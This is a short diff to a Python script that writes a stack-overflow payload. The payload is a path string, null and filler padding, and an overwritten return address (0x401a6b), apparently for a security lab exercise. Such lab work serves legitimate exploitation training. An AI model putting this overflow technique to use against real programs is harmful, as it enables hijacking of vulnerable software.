@@ -5,6 +5,6 @@ TODO: replace the empty payload with the bytes required by the lab.
 """
 import sys
 
-payload = b"attack/malware" + b"\x00\x00" + b"B"*8 + (0x401a6b).to_bytes(8, "little")
+payload = b"./malware" + b"\x00" * 7 + b"B" * 8 + (0x401a6b).to_bytes(8, "little")
 
 sys.stdout.buffer.write(payload)
